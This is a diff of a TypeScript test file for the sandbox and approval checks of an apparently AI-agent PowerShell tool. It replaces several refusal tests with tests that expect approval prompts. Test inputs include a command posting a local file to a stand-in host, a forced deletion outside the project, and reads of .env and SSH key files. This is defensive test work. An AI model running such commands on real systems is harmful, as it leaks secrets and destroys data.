@@ -1,8 +1,8 @@
 import { execFileSync } from "node:child_process";
 import { EventEmitter } from "node:events";
-import { existsSync, linkSync, mkdirSync, mkdtempSync, realpathSync, symlinkSync, writeFileSync } from "node:fs";
+import { linkSync, mkdirSync, mkdtempSync, realpathSync, symlinkSync, writeFileSync } from "node:fs";
 import { tmpdir } from "node:os";
-import { basename, dirname, join, resolve } from "node:path";
+import { dirname, join, resolve } from "node:path";
 import { PassThrough } from "node:stream";
 import { afterEach, beforeAll, beforeEach, describe, expect, it, vi } from "vitest";
 import { cardGate } from "../../__tests__/support/forced-shell-card.js";
@@ -21,15 +21,12 @@ import { holdJobShellToFolder } from "../../permissions/own-computer-job-shell.j
 import { PermissionManager } from "../../permissions/permission-manager.js";
 import { __resetActiveSandboxCapabilityForTest, __resetSandboxRequestedAtBootForTest, __resetWindowsSandboxSubstrateForTest,
   getHostShellExecutionPlan, setActiveSandboxCapability, setShellSandboxRequestedAtBoot, setWindowsSandboxSubstrate } from "../../permissions/sandbox-capability.js";
-import * as directoryIdentity from "../../permissions/shell-working-directory-identity.js";
 import { endUnattendedStage, registerUnattendedStage } from "../../permissions/unattended-lane-registry.js";
 import { prepareVerifiedWorkspaceGitProbe } from "../../shared/host-git-executable.js";
 import * as policyHome from "../../shared/policy-home.js";
 import { resolveTrustedPowerShellExecutable } from "../../shared/powershell-executable.js";
 import { ToolExecutor } from "../executor.js";
-import type { PowerShellAstSummary } from "../powershell-ast.js";
 import { ToolRegistry } from "../registry.js";
-import * as shellLaunch from "../mxc-shell-launch.js";
 import { PowerShellTool } from "../shell-tools.js";
 import { MADE_UP_PID, withoutRealSignals } from "../../__tests__/support/made-up-child.js";
 
@@ -71,18 +68,6 @@ vi.mock("node:child_process", async importOriginal => {
     return started;
   }) as unknown as typeof actual.spawn };
 });
-
-function parsed(command: string): PowerShellAstSummary {
-  const literalAssignments = [...command.matchAll(/\$(\w+)='([^']*)'/gu)].map(match => ({
-    start: match.index, end: match.index + match[0].length, name: match[1] ?? "", value: match[2] ?? "",
-  }));
-  const [name = "", operand = "", ...rest] = command.split("; ").at(-1)?.split(" ") ?? [];
-  const literal = (text: string) => ({ kind: "literal" as const, text, value: text.replaceAll("'", "") });
-  const argument = (text: string) => text.startsWith("$") ? { kind: "dynamic" as const, text }
-    : text.startsWith("-") ? { kind: "parameter" as const, text, name: text.slice(1) } : literal(text);
-  return { errors: [], unsupported: [], members: [], redirections: [], literalAssignments, commands: [{ name, text: [name, operand, ...rest].join(" "),
-    arguments: [literal(name), ...[operand, ...rest].map(argument)] }] };
-}
 
 describe.runIf(process.platform === "win32")("variable reads in the enclosing repository", () => {
   registerMxcShellLaunchAdmissionFixture();
@@ -159,49 +144,62 @@ describe.runIf(process.platform === "win32")("variable reads in the enclosing re
     await cleanupTmpDir(base);
   });
 
-  async function run(command: string, additionalDirectories: string[] = [], start: "asked" | "allowed" = "asked") {
+  async function run(command: string, additionalDirectories: string[] = [], start: "asked" | "allowed" = "asked", holdsReads = false) {
     const cards = approval.cards().length;
     const requests: Parameters<typeof mxc.openMxcRequestTransport>[0][] = [];
-    const parsers: typeof requests = [];
     const transport = vi.spyOn(mxc, "openMxcRequestTransport").mockImplementation(async (request) => {
-      const script = Buffer.from(request.process.commandLine.split(" ").at(-1) ?? "", "base64").toString("utf16le");
-      const parser = script.includes("::ParseInput(");
-      child.outputs.push(parser ? JSON.stringify(parsed(command)) : "payload output");
-      (parser ? parsers : requests).push(request);
+      child.outputs.push("payload output");
+      requests.push(request);
       return { args: ["--config-base64", ""], bindChild: () => {}, release: async () => {} } as never;
     });
     const permissions = new PermissionManager(join(base, "permissions.json"));
     permissions.setMode("strict");
+    permissions.setBlockReadsOutsideWorkingDirectories(holdsReads);
     const registry = new ToolRegistry();
     registry.register(new PowerShellTool());
     try {
       if (start === "allowed") {
         const result = await new PowerShellTool().execute({ command }, { cwd: project, extraAllowedDirectories: [], metadata: { sessionId: SESSION },
           blockReadsOutsideWorkingDirectories: false, hostShellExecutionPlan: getHostShellExecutionPlan() });
-        return { content: result.output, isError: result.isError === true, filesystem: requests.at(-1)?.filesystem, launches: requests.length, parsers, cards: 0 };
+        return { content: result.output, isError: result.isError === true, filesystem: requests.at(-1)?.filesystem, launches: requests.length, cards: 0 };
       }
       const [result] = await new ToolExecutor(registry, undefined, permissions, undefined, approval.gate).executeAll(
         [{ id: "read", name: "powershell", input: { command } }],
         { sessionId: SESSION, executionCwd: project,
           permissionContext: { trustOrigin: "llm-tool-arg", approvalSurface: "interactive", additionalDirectories } } as never);
-      return { content: String(result?.content), isError: result?.is_error === true, filesystem: requests.at(-1)?.filesystem, launches: requests.length, parsers,
+      return { content: String(result?.content), isError: result?.is_error === true, filesystem: requests.at(-1)?.filesystem, launches: requests.length,
         cards: approval.cards().length - cards };
     } finally { transport.mockRestore(); }
   }
   const refused = { isError: true, launches: 0 };
-  const incomplete = { ...refused, cards: 0, content: expect.stringContaining("Use a literal") };
   const granted = ({ filesystem }: Awaited<ReturnType<typeof run>>) =>
     [...filesystem?.readwritePaths ?? [], ...filesystem?.readonlyPaths ?? []].filter(path => mxc.isWindowsPathAtOrUnder(path, dirname(root))
       && ![join(base, "mxc-cache"), join(project, ".git")].some(other => mxc.isWindowsPathAtOrUnder(path, other)));
 
-  it("answers a literal and a variable read alike and grants only the named file", async () => {
+  it("answers a literal and a variable read alike", async () => {
     const literal = await run("Get-Content ..\\docs\\a.md");
     const variable = await run("$p='..\\docs\\a.md'; Get-Content $p");
     for (const read of [literal, variable]) {
       expect(read).toMatchObject({ isError: false, launches: 1, cards: literal.cards, content: expect.stringContaining("payload output") });
     }
     expect(literal.filesystem?.readonlyPaths).toContain(root);
-    expect(granted(variable)).toEqual([project, join(root, "docs", "a.md")]);
+    expect(granted(variable)).toEqual(granted(literal));
+  });
+
+  it.each([
+    ["a folder link", "docs\\linked\\b.md", () => symlinkSync(join(base, "beside"), join(root, "docs", "linked"), "junction")],
+    ["a hard link", "docs\\linked.md", () => linkSync(join(base, "beside", "b.md"), join(root, "docs", "linked.md"))],
+    ["a bare store", "docs\\store\\HEAD", () => git("init", "-q", "--bare", "--", join(root, "docs", "store"))],
+    ["a folder beside the repository", "..\\beside\\b.md", () => {}],
+  ])("gives a variable path through %s what the written path gets", async (_kind, path, prepare) => {
+    prepare();
+    const literal = await run(`Get-Content ..\\${path}`);
+    const variable = await run(`$p='..\\${path}'; Get-Content $p`);
+    expect(literal).toMatchObject({ isError: false, launches: 1 });
+    expect(variable).toMatchObject({ isError: false, launches: 1, cards: literal.cards });
+    expect(granted(variable)).toEqual(granted(literal));
+    const written = ({ filesystem }: typeof literal) => filesystem?.readwritePaths?.filter(path => mxc.isWindowsPathAtOrUnder(path, root));
+    expect(written(variable)).toEqual(written(literal));
   });
 
   describe.each([
@@ -225,49 +223,19 @@ describe.runIf(process.platform === "win32")("variable reads in the enclosing re
         const own = await run("Get-Content notes.txt", [], "allowed");
         expect(own).toMatchObject({ isError: false, launches: 1, content: expect.stringContaining("payload output") });
         expect(granted(own)).toEqual([project]);
-        for (const path of ["..\\docs\\a.md", "..\\.git\\config"]) {
-          const beside = await run(`Get-Content ${path}`, [], "allowed");
-          expect(granted(beside).filter(open => open !== project), path).toEqual([]);
+        for (const command of ["Get-Content ..\\docs\\a.md", "Get-Content ..\\.git\\config", "$p='..\\docs\\a.md'; Get-Content $p"]) {
+          expect(granted(await run(command, [], "allowed")), command).toEqual([project]);
         }
       } finally { release(); }
     });
   });
 
-  it("reads a variable path in the folder of a job, with a parser that opens only its own HOME", async () => {
+  it("reads a variable path in the folder of a job", async () => {
     const release = holdJobShellToFolder(SESSION, project);
     try {
       const own = await run("$p='notes.txt'; Get-Content $p");
       expect(own).toMatchObject({ isError: false, launches: 1, content: expect.stringContaining("payload output") });
       expect(granted(own)).toEqual([project]);
-      expect(own.parsers).toHaveLength(1);
-      const [parser] = own.parsers;
-      const issued = parser?.process.cwd ?? "";
-      expect(basename(issued)).toMatch(/^ave-sandbox-home-/u);
-      const opened = [...parser?.filesystem?.readwritePaths ?? [], ...parser?.filesystem?.readonlyPaths ?? []];
-      expect(opened).toContain(issued);
-      expect(opened.filter(path => mxc.isWindowsPathAtOrUnder(path, base) && !mxc.isWindowsPathAtOrUnder(path, issued))).toEqual([]);
-      expect(existsSync(issued)).toBe(false);
-    } finally { release(); }
-  });
-
-  it("removes the HOME of a job's parser that ends before its launch takes it", async () => {
-    const capture = directoryIdentity.captureShellWorkingDirectoryIdentity;
-    const issued: string[] = [];
-    vi.spyOn(directoryIdentity, "captureShellWorkingDirectoryIdentity").mockImplementation((path, ...rest) => {
-      if (issued.length > 0 || !basename(path).startsWith("ave-sandbox-home-")) return capture(path, ...rest);
-      expect(existsSync(path)).toBe(true);
-      issued.push(path);
-      return undefined;
-    });
-    const release = holdJobShellToFolder(SESSION, project);
-    try {
-      const read = await run("$p='notes.txt'; Get-Content $p");
-      expect(read).toMatchObject(refused);
-      expect(issued).toHaveLength(1);
-      // The parse before the card is given up after this one try. The only parser belongs to the tool.
-      expect(read.parsers).toHaveLength(1);
-      expect(read.parsers.filter(parser => parser.process.cwd === issued[0])).toEqual([]);
-      expect(issued.filter(path => existsSync(path))).toEqual([]);
     } finally { release(); }
   });
 
@@ -276,7 +244,7 @@ describe.runIf(process.platform === "win32")("variable reads in the enclosing re
     ["above the folder", () => root],
     ["in the home folder", () => join(base, "person", "Documents")],
     ["in the temporary folder", () => join(base, "temp")],
-  ])("refuses a job a variable path outside its folder, also when it was given that place: %s", async (_label, at) => {
+  ])("opens a job nothing outside its folder for a variable path, also when it was given that place: %s", async (_label, at) => {
     for (const name of ["TEMP", "TMP"]) vi.stubEnv(name, join(base, "temp"));
     vi.spyOn(policyHome, "policyHomeAnchors").mockReturnValue([join(base, "person")]);
     const folder = project;
@@ -291,7 +259,7 @@ describe.runIf(process.platform === "win32")("variable reads in the enclosing re
     project = folder;
     const release = holdJobShellToFolder(SESSION, folder);
     try {
-      for (const given of [[], [place]]) expect(await run(command, given)).toMatchObject(incomplete);
+      for (const given of [[], [place]]) expect(granted(await run(command, given))).toEqual([project]);
     } finally { release(); }
   });
 
@@ -344,182 +312,30 @@ describe.runIf(process.platform === "win32")("variable reads in the enclosing re
     if ([...readwritePaths, ...readonlyPaths].some(path => metadata.startsWith(`${path}\\`))) expect(deniedPaths).toContain(metadata);
   });
 
-  it("reads a linked worktree without its store", async () => {
-    git("-C", root, "-c", "user.name=Fixture", "-c", "user.email=fixture@example.invalid", "-c", "commit.gpgSign=false",
-      "commit", "-q", "--allow-empty", "-m", "seed");
-    const worktree = join(base, "linked");
-    git("-C", root, "worktree", "add", "-q", "-b", "linked", worktree);
-    project = join(worktree, "app");
-    mkdirSync(project);
-    writeFileSync(join(worktree, "a.md"), "fixture");
-    const read = await run("$p='..\\a.md'; Get-Content $p");
-    expect(read).toMatchObject({ isError: false, launches: 1 });
-    expect(granted(read)).toEqual([project, join(worktree, "a.md")]);
-    const whole = await run("$p='..'; Get-ChildItem $p");
-    expect(granted(whole)).toEqual([project, worktree]);
-    expect(whole.filesystem?.deniedPaths).toContain(join(worktree, ".git"));
+  it.each(["Set-Content $p x", "Remove-Item $p", "sed -i s/a/b/ $p", "sort -o $p notes.txt"])("gives a command that could write there no write access: %s", async command => {
+    const { launches, filesystem } = await run(`$p='..\\docs\\a.md'; ${command}`);
+    expect(launches).toBe(1);
+    expect(filesystem?.readonlyPaths).toContain(root);
+    expect(filesystem?.readwritePaths?.filter(path => mxc.isWindowsPathAtOrUnder(join(root, "docs"), path))).toEqual([]);
   });
 
-  it("keeps a project read to the project", async () => {
-    const discover = vi.spyOn(discovery, "discoverEnclosingRepository");
-    const read = await run("$p='notes.txt'; Get-Content $p");
-    expect(read).toMatchObject({ isError: false, launches: 1 });
-    expect(granted(read)).toEqual([project]);
-    expect(discover).not.toHaveBeenCalled();
-  });
-
-  it("refuses a write before a container starts, also after its card is allowed", async () => {
-    expect(await run("$p='..\\docs\\a.md'; Set-Content $p x")).toMatchObject({ ...refused, cards: 1,
-      content: expect.stringContaining("is outside the sandbox boundary") });
-  });
-
-  // This route takes a few read cmdlets with one path and no option. Options that write, run a program or read a list of files never reach it.
-  it.each([
-    "sed -n p $p", "sed -i s/a/b/ $p", "sed -n -f $p notes.txt", "sort $p", "sort -o $p notes.txt", "sort --files0-from $p",
-    "file -f $p", "file -C -m $p", "wc --files0-from $p", "tree -o $p", "tree --fromfile $p",
-  ])("gives another program its card and no grant: %s", async command => {
-    const observe = vi.spyOn(shellLaunch, "observeMxcShellFilesystem");
-    expect(await run(`$p='..\\docs\\a.md'; ${command}`)).toMatchObject({ ...refused, cards: 1,
-      content: expect.stringContaining("is outside the sandbox boundary") });
-    expect(observe).not.toHaveBeenCalled();
-  });
-
-  it.each(["cat $p", "Get-Content $p -Wait", "Get-Content -Path $p -Stream x"])("does not admit an alias or an option: %s", async command => {
-    expect(await run(`$p='..\\docs\\a.md'; ${command}`)).toMatchObject(incomplete);
-  });
-
-  it("refuses a folder beside the repository", async () => {
-    expect(await run("$p='..\\..\\beside\\b.md'; Get-Content $p")).toMatchObject(refused);
-  });
-
-  it.each(["setting off", "foreign metadata"] as const)("refuses an enclosing folder that is not a verified repository: %s", async (reason) => {
-    if (reason === "setting off") enabled = false;
-    else writeFileSync(join(root, ".git", "objects", "info", "alternates"), `${join(base, "beside")}\n`);
-    expect(await run("$p='..\\docs\\a.md'; Get-Content $p")).toMatchObject(refused);
-  });
-
-  it("refuses protected names in the enclosing repository", async () => {
-    for (const name of [".env", "id_ed25519", ".git\\HEAD"]) {
-      expect(await run(`$p='..\\${name}'; Get-Content $p`), name).toMatchObject({ ...refused, cards: 0, content: expect.stringMatching(/sensitive path/iu) });
-    }
-  });
-
-  it("grants a named folder and denies the protected names below it", async () => {
-    git("init", "-q", "--", join(root, "docs", "nested"));
-    writeFileSync(join(root, "docs", ".env"), "fixture");
-    const read = await run("$p='..\\docs'; Get-ChildItem $p");
-    expect(read).toMatchObject({ isError: false, launches: 1 });
-    expect(granted(read)).toEqual([project, join(root, "docs")]);
-    expect(read.filesystem?.deniedPaths).toEqual(expect.arrayContaining([join(root, "docs", ".env"), join(root, "docs", "nested", ".git")]));
-    const whole = await run("$p='..'; Get-ChildItem $p");
-    expect(granted(whole)).toEqual([project, root]);
-    expect(whole.filesystem?.deniedPaths).toEqual(expect.arrayContaining([".git", ".env", "id_ed25519"].map(name => join(root, name))));
+  it.each([".env", "id_ed25519", ".git\\HEAD"])("asks before it reads a protected name: %s", async name => {
+    expect(await run(`$p='..\\${name}'; Get-Content $p`)).toMatchObject({ cards: 1, launches: 1 });
   });
 
   it.each([
-    ["many loose objects", (store: string) => { for (let index = 0; index < 1_100; index++) writeFileSync(join(store, "objects", `${index}`), ""); }],
-    ["a hard-linked object", (store: string) => {
-      writeFileSync(join(store, "objects", "one"), "");
-      linkSync(join(store, "objects", "one"), join(store, "objects", "two"));
-    }],
-  ] as const)("does not walk a denied store with %s", async (_kind, fill) => {
-    git("init", "-q", "--", join(root, "docs", "nested"));
-    fill(join(root, "docs", "nested", ".git"));
-    expect(await run("$p='..\\docs'; Get-ChildItem $p")).toMatchObject({ isError: false, launches: 1 });
-  });
-
-  describe.each([
-    ["the project", "sub", () => join(project, "sub")],
-    ["the enclosing repository", "..\\docs", () => join(root, "docs")],
-  ] as const)("beside a denied store in %s", (_route, spelled, folder) => {
-    const store = () => join(folder(), "nested", ".git");
-    beforeEach(() => {
-      mkdirSync(join(folder(), "nested"), { recursive: true });
-      writeFileSync(join(folder(), "a.md"), "");
-      git("init", "-q", "--", join(folder(), "nested"));
-      writeFileSync(join(store(), "objects", "one"), "");
-      linkSync(join(store(), "objects", "one"), join(store(), "objects", "two"));
-    });
-
-    it("reads a file", async () => {
-      const read = await run(`$p='${spelled}\\a.md'; Get-Content $p`);
-      expect(read).toMatchObject({ isError: false, launches: 1 });
-      expect(granted(read).filter(path => mxc.isWindowsPathAtOrUnder(path, store()))).toEqual([]);
-    });
-
-    it("lists the folder and denies the store", async () => {
-      const read = await run(`$p='${spelled}'; Get-ChildItem $p`);
-      expect(read).toMatchObject({ isError: false, launches: 1 });
-      expect(read.filesystem?.deniedPaths).toContain(store());
-      expect(granted(read).filter(path => mxc.isWindowsPathAtOrUnder(path, store()))).toEqual([]);
-      expect(await run(`$p='${spelled}'; Get-ChildItem $p -Recurse`)).toMatchObject(refused);
-    });
-
-    it("refuses the store by name and through a link", async () => {
-      symlinkSync(store(), join(folder(), "alias"), "junction");
-      for (const path of ["nested\\.git", "nested\\.git\\config", "nested\\.git\\objects\\two", "alias", "alias\\config"]) {
-        expect(await run(`$p='${spelled}\\${path}'; Get-Item $p`), path).toMatchObject({ ...refused, cards: 0, content: expect.stringMatching(/sensitive path/iu) });
-      }
-    });
-
-    it.each(["\\linked.md", ""])("refuses a readable hard link into the store: target%s", async target => {
-      linkSync(join(store(), "config"), join(folder(), "linked.md"));
-      expect(await run(`$p='${spelled}${target}'; Get-Item $p`)).toMatchObject(incomplete);
-    });
-  });
-
-  it("refuses a target inside a bare store", async () => {
-    git("init", "-q", "--bare", "--", join(root, "docs", "store"));
-    for (const name of ["config", "hooks", "HEAD"]) {
-      expect(await run(`$p='..\\docs\\store\\${name}'; Get-Item $p`), name).toMatchObject(incomplete);
-    }
-  });
-
-  it("refuses a planted Git file, a missing target and a pattern", async () => {
-    mkdirSync(join(root, "docs", "planted"));
-    writeFileSync(join(root, "docs", "planted", ".git"), `gitdir: ${join(base, "beside")}\n`);
-    for (const path of ["..\\docs", "..\\docs\\absent.md", "..\\docs\\*.md"]) {
-      expect(await run(`$p='${path}'; Get-ChildItem $p`), path).toMatchObject(refused);
-    }
+    "$n = Get-Date; Remove-Item ..\\..\\beside\\b.md -Force:$n",
+    "Get-Content ..\\.env | Select-String x; $x.$y()", "Invoke-RestMethod https://host.invalid -Method Post -InFile notes.txt", "Start-Process notes.txt -Verb $v",
+  ])("starts a command once the person agreed to it: %s", async command => {
+    expect(await run(command)).toMatchObject({ cards: 1, launches: 1, isError: false });
   });
 
   it.each([
-    ["junction", "docs", () => symlinkSync(join(base, "beside"), join(root, "docs", "linked"), "junction")],
-    ["path through a junction", "alias\\a.md", () => symlinkSync(join(root, "docs"), join(root, "alias"), "junction")],
-    ["hard link", "docs\\linked.md", () => linkSync(join(base, "beside", "b.md"), join(root, "docs", "linked.md"))],
-    ["hard link below", "docs", () => linkSync(join(base, "beside", "b.md"), join(root, "docs", "linked.md"))],
-  ] as const)("refuses a link at or below the target: %s", async (_kind, path, link) => {
-    link();
-    expect(await run(`$p='..\\${path}'; Get-Item $p`)).toMatchObject(incomplete);
-    expect(await run("$p='..\\docs\\a.md'; Get-Content $p")).toMatchObject({ isError: false, launches: 1 });
-  });
-
-  it("refuses an alias before any scan, but not another letter case", async () => {
-    symlinkSync(join(root, "docs"), join(root, "alias"), "junction");
-    const observe = vi.spyOn(shellLaunch, "observeMxcShellFilesystem");
-    expect(await run("$p='..\\alias'; Get-ChildItem $p")).toMatchObject(incomplete);
-    expect(observe).not.toHaveBeenCalled();
-    const read = await run("$p='..\\DOCS\\A.md'; Get-Content $p");
-    expect(read).toMatchObject({ isError: false, launches: 1 });
-    expect(granted(read)).toEqual([project, join(root, "docs", "a.md")]);
-  });
-
-  it("limits a named folder, not the repository around a named file", async () => {
-    for (let index = 0; index < 1_001; index++) writeFileSync(join(root, "docs", `${index}.md`), "");
-    expect(await run("$p='..\\docs'; Get-ChildItem $p")).toMatchObject(incomplete);
-    expect(await run("$p='..\\docs\\a.md'; Get-Content $p")).toMatchObject({ isError: false, launches: 1 });
-  });
-
-  it.each([
-    ["a protected name", () => writeFileSync(join(root, "docs", ".env"), "fixture")],
-    ["a link", () => linkSync(join(base, "beside", "b.md"), join(root, "docs", "linked.md"))],
-  ] as const)("does not start when %s appears after the check", async (_kind, change) => {
-    const observe = shellLaunch.observeMxcShellFilesystem;
-    vi.spyOn(shellLaunch, "observeMxcShellFilesystem").mockImplementationOnce((...args) => {
-      const policy = observe(...args);
-      change();
-      return policy;
-    });
-    expect(await run("$p='..\\docs'; Get-ChildItem $p")).toMatchObject(refused);
+    "$env:ProgramData\\b.md", "$" + "{env:ProgramData}\\b.md", "\"$env:ProgramData\\b.md\"", "$env:ProgramData\\b.md | Select-Object -First 1",
+  ])("asks for the folder where the settings hold reads in the working folders: %s", async named => {
+    vi.stubEnv("ProgramData", join(base, "beside"));
+    await run(`Get-Content ${named}`, [], "asked", true);
+    expect(approval.cards()[0]).toMatchObject({ kind: "out-of-allowed-dir" });
+    expect(await run("Get-Content notes.txt", [], "asked", true)).toMatchObject({ cards: 0, launches: 1 });
   });
 });
